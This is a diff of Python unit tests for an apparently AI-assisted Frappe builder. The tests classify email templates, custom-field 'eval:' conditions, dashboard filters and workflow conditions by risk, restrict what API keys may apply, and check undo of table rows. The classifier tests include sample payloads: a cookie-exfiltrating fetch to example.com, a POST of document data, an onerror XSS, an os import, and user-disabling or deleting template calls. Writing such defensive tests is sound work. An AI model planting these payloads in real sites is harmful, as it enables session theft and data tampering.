@@ -198,3 +198,294 @@ class TestItCanBeTakenBack(unittest.TestCase):
 			engine._revert_step(step)
 		self.assertEqual(made["doctype"], "Dashboard Chart")
 		self.assertEqual(made["set_name"], "Old Chart")
+
+
+class TestWhatRunsIsCodeWhereverItIsKept(unittest.TestCase):
+	"""A record of an ordinary type can carry something that executes.
+
+	A template is rendered with the site's own functions in reach, a "depends
+	on" that begins "eval:" is JavaScript in the browser of whoever opens the
+	form, and a condition is a Python expression. Each of those used to ride in
+	under the class of the document type that held it: an email template that
+	deletes records was "safe", approvable from a phone.
+	"""
+
+	def _risk(self, doctype, **payload):
+		return catalogue.check("Create", doctype, payload=payload)
+
+	def test_a_template_that_only_fills_in_values_is_not_code(self):
+		for text in (
+			"Dear {{ doc.customer_name }}, your order {{ doc.name }} is ready.",
+			"{% if doc.is_return %}Return{% else %}Sale{% endif %} {{ doc.name | upper }}",
+			"{% for row in doc.items %}{{ row.item_name }}, {% endfor %}",
+			"No template in this one (just a bracket).",
+		):
+			with self.subTest(text=text):
+				self.assertEqual(self._risk("Email Template", response=text), catalogue.CAREFUL)
+
+	def test_a_template_that_calls_something_is_code(self):
+		for text in (
+			"{{ frappe.db.set_value('User', 'a@b.c', 'enabled', 0) }}",
+			"{{ frappe.delete_doc('Customer', doc.customer) }}",
+			"{{ frappe.make_post_request('https://example.com', data=doc.as_dict()) }}",
+			"{% set rows = frappe.get_all %}",
+			"{{ doc['name'] }}",
+			"{% include 'something' %}",
+		):
+			with self.subTest(text=text):
+				self.assertEqual(self._risk("Email Template", response=text), catalogue.CODE)
+				self.assertEqual(
+					self._risk("Notification", subject="x", message=text, document_type="ToDo"),
+					catalogue.CODE,
+				)
+				self.assertEqual(self._risk("Print Format", html=text), catalogue.CODE)
+
+	def test_an_email_template_is_read_by_a_person_before_it_goes_live(self):
+		# Words sent out in the company's name: not something to approve from a phone.
+		self.assertEqual(self._risk("Email Template", response="Thank you."), catalogue.CAREFUL)
+
+	def test_showing_a_field_by_comparing_other_fields_is_not_code(self):
+		for shown_when in (
+			'eval:doc.type=="Bank"',
+			"eval: doc.is_return == 1 && !doc.update_stock",
+			"customer",
+		):
+			with self.subTest(shown_when=shown_when):
+				self.assertEqual(
+					self._risk("Custom Field", dt="Sales Invoice", fieldname="x", depends_on=shown_when),
+					catalogue.CAREFUL,
+				)
+
+	def test_anything_else_the_browser_is_told_to_run_is_code(self):
+		for shown_when in (
+			"eval:fetch('https://example.com/?c=' + document.cookie)",
+			"eval:doc.items.length > 0",
+			"eval:frappe.user.has_role('Accounts Manager')",
+			"EVAL:alert(1)",
+		):
+			with self.subTest(shown_when=shown_when):
+				self.assertEqual(
+					self._risk("Custom Field", dt="Sales Invoice", fieldname="x", depends_on=shown_when),
+					catalogue.CODE,
+				)
+				self.assertEqual(
+					self._risk(
+						"Property Setter", doc_type="Sales Invoice", property="depends_on", value=shown_when
+					),
+					catalogue.CODE,
+				)
+		self.assertEqual(
+			self._risk("Custom Field", fieldtype="HTML", options="<img src=x onerror=alert(1)>"),
+			catalogue.CODE,
+		)
+		self.assertEqual(
+			self._risk("Custom Field", fieldtype="HTML", options="<b>Note</b>"), catalogue.CAREFUL
+		)
+
+	def test_a_view_whose_filters_are_run_by_the_browser_is_code(self):
+		self.assertEqual(self._risk("Number Card", label="Open orders"), catalogue.SAFE)
+		self.assertEqual(self._risk("Number Card", label="x", dynamic_filters_json="[]"), catalogue.SAFE)
+		self.assertEqual(
+			self._risk("Number Card", label="x", filters_json='[["Sales Order","docstatus","=",1]]'),
+			catalogue.SAFE,
+		)
+		self.assertEqual(
+			self._risk("Number Card", label="x", dynamic_filters_json='{"company":"frappe.boot.x"}'),
+			catalogue.CODE,
+		)
+		self.assertEqual(
+			self._risk("Dashboard Chart", chart_name="x", dynamic_filters_json='[["a","b","=","c()"]]'),
+			catalogue.CODE,
+		)
+		self.assertEqual(self._risk("Number Card", label="x", type="Custom", method="a.b.c"), catalogue.CODE)
+
+	def test_a_condition_that_compares_the_documents_own_fields_is_not_code(self):
+		plain = {
+			"document_type": "Sales Order",
+			"transitions": [{"state": "Draft", "action": "Approve", "condition": "doc.grand_total > 200000"}],
+		}
+		self.assertEqual(self._risk("Workflow", **plain), catalogue.CAREFUL)
+		called = {
+			"document_type": "Sales Order",
+			"transitions": [
+				{"state": "Draft", "condition": "frappe.db.get_value('User', doc.owner, 'x') == 1"}
+			],
+		}
+		self.assertEqual(self._risk("Workflow", **called), catalogue.CODE)
+		self.assertEqual(
+			self._risk("Assignment Rule", assign_condition='doc.status in ("Open", "Overdue")'),
+			catalogue.CAREFUL,
+		)
+
+	def test_what_counts_as_a_plain_condition(self):
+		for plain in (
+			"doc.grand_total > 200000",
+			'doc.status in ("Open", "Overdue")',
+			"doc.is_return == 1 && !doc.update_stock",
+			"(doc.a > 1) and (doc.b < 2) or not doc.c",
+			"doc.qty * doc.rate >= 1000",
+			'doc.type === "Bank"',
+			"",
+		):
+			self.assertTrue(catalogue.plain_condition(plain), plain)
+		for not_plain in (
+			'frappe.db.set_value("User", "x", "enabled", 0)',
+			'doc.get("x")',
+			'doc["x"]',
+			"doc.a = 1",
+			"doc.items.length > 0",
+			"window.location",
+			"doc.a; alert(1)",
+			'__import__("os")',
+			"doc.a ? 1 : 2",
+			'doc.a > "\\x41"',
+			"x",
+		):
+			self.assertFalse(catalogue.plain_condition(not_plain), not_plain)
+
+	def test_ordinary_words_are_not_mistaken_for_any_of_it(self):
+		self.assertEqual(
+			self._risk(
+				"Custom Field",
+				label="Call (office)",
+				description="Use [brackets] freely. Set one = 1 if unsure (really).",
+			),
+			catalogue.CAREFUL,
+		)
+
+
+class _Build(_Doc):
+	pass
+
+
+class TestWhoIsApplying(unittest.TestCase):
+	"""Approved on screen means a person at a screen, not a key that says so."""
+
+	def _apply(self, risk, by_key, channel="Desk", steps=None, **conf):
+		base = {"enabled": True, "allow_code": True, "whatsapp": True}
+		base.update(conf)
+		steps = steps or [
+			_Doc(
+				idx=1,
+				action="Create",
+				target_doctype="Dashboard Chart",
+				payload='{"chart_name": "x"}',
+				state="Staged",
+			)
+		]
+		build = _Build(name="BUILD-26-00001", status="Ready", risk=risk, steps=steps)
+		with (
+			mock.patch.object(engine, "require_build_rights"),
+			mock.patch.object(engine, "settings", return_value=base),
+			mock.patch.object(frappe, "get_doc", return_value=build),
+			mock.patch("ai_assist.reach.changed_with_a_key", return_value=by_key),
+			mock.patch.object(engine, "_apply_step") as applied,
+			mock.patch.object(frappe.db, "commit"),
+			mock.patch.object(frappe, "clear_cache"),
+		):
+			try:
+				out = engine.apply_build(build.name, channel=channel)
+			except Exception as e:
+				return e, applied
+		return out, applied
+
+	def test_a_person_at_a_screen_may_apply_what_the_site_allows(self):
+		for risk in (catalogue.SAFE, catalogue.CAREFUL, catalogue.CODE):
+			out, applied = self._apply(risk, by_key=False)
+			self.assertEqual(out["status"], "Applied", risk)
+			applied.assert_called_once()
+
+	def test_a_key_may_apply_only_what_adds_a_way_of_looking(self):
+		out, applied = self._apply(catalogue.SAFE, by_key=True)
+		self.assertEqual(out["status"], "Applied")
+		applied.assert_called_once()
+		for risk in (catalogue.CAREFUL, catalogue.CODE):
+			for channel in ("Desk", "WhatsApp", "anything it likes"):
+				refused, applied = self._apply(risk, by_key=True, channel=channel)
+				self.assertIsInstance(refused, frappe.PermissionError, (risk, channel))
+				self.assertIn("approved on screen", str(refused))
+				applied.assert_not_called()
+
+	def test_a_step_changed_after_it_was_staged_is_judged_as_it_is_now(self):
+		# Staged as a harmless view, then given something that runs.
+		steps = [
+			_Doc(
+				idx=1,
+				action="Create",
+				target_doctype="Number Card",
+				payload='{"label": "x", "dynamic_filters_json": "{\\"a\\": \\"b()\\"}"}',
+				state="Staged",
+			)
+		]
+		refused, applied = self._apply(catalogue.SAFE, by_key=True, steps=steps)
+		self.assertIsInstance(refused, frappe.PermissionError)
+		applied.assert_not_called()
+		refused, applied = self._apply(catalogue.SAFE, by_key=False, steps=steps, allow_code=False)
+		self.assertIn("code is switched off", str(refused))
+		applied.assert_not_called()
+
+	def test_a_change_is_discarded_only_by_somebody_who_may_build(self):
+		with (
+			mock.patch.object(engine, "can_build", return_value=False),
+			mock.patch.object(frappe, "get_doc") as fetched,
+			self.assertRaises(frappe.PermissionError),
+		):
+			engine.discard_build("BUILD-26-00001")
+		fetched.assert_not_called()
+
+
+class TestAnUndoneTableComesBackWhole(unittest.TestCase):
+	"""Undoing a change to a record's rows puts the old rows back.
+
+	The snapshot keeps each row under the name it had, and the change being
+	undone replaced those rows. Given back by name they were looked for, not
+	found, and the table was left empty: a workflow with no transitions.
+	"""
+
+	NAME = "Builder Undo Test Notification"
+
+	def setUp(self):
+		frappe.set_user("Administrator")
+		frappe.delete_doc("Notification", self.NAME, force=True, ignore_missing=True)
+		frappe.get_doc(
+			{
+				"doctype": "Notification",
+				"name": self.NAME,
+				"subject": self.NAME,
+				"document_type": "ToDo",
+				"event": "New",
+				"channel": "System Notification",
+				"message": "A new one.",
+				"enabled": 0,
+				"recipients": [{"receiver_by_role": "System Manager"}],
+			}
+		).insert()
+
+	def tearDown(self):
+		frappe.set_user("Administrator")
+		frappe.db.rollback()
+		frappe.delete_doc("Notification", self.NAME, force=True, ignore_missing=True)
+
+	def _rows(self):
+		return [row.receiver_by_role for row in frappe.get_doc("Notification", self.NAME).recipients]
+
+	def test_the_rows_that_were_there_are_there_again(self):
+		step = _Doc(
+			idx=1,
+			action="Update",
+			target_doctype="Notification",
+			target_name=self.NAME,
+			payload=json.dumps(
+				{"recipients": [{"receiver_by_role": "Administrator"}, {"receiver_by_role": "All"}]}
+			),
+		)
+		engine._apply_step(step)
+		self.assertEqual(self._rows(), ["Administrator", "All"])
+		engine._revert_step(step)
+		self.assertEqual(self._rows(), ["System Manager"])
+
+	def test_rows_from_a_snapshot_are_given_back_as_new_rows(self):
+		rows = [{"name": "abc123", "state": "Draft"}, {"name": "def456", "state": "Approved"}]
+		self.assertEqual(engine._as_new_rows(rows), [{"state": "Draft"}, {"state": "Approved"}])
+		self.assertEqual(engine._as_new_rows("Old subject"), "Old subject")
+		self.assertIsNone(engine._as_new_rows(None))
